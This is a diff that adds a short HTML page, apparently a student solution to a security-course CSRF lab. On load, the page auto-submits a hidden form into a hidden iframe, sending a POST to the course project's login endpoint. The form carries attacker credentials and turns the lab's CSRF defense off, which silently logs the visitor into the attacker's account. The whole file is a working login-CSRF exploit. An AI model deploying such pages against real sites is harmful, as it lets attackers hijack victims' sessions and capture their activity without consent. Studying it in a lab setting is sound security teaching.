@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<body>
+
+<iframe name="frame" hidden> </iframe>
+<form action="https://project2.ecen4133.org/login" method="POST" id="login-form" target="frame">
+  <input type="hidden" name="username" value="attacker" />
+  <input type="hidden" name="password" value="l33th4x" />
+  <input type="hidden" name="xssdefense" value="4" />
+  <input type="hidden" name="csrfdefense" value="0" />
+</form>
+<script>
+  document.getElementById('login-form').submit();
+</script>
+
+</body>
+</html>
+
+<!-- The <iframe creates a hidden browser frame. When the form submits, the server's response is loaded into the iframe, not the main page -->
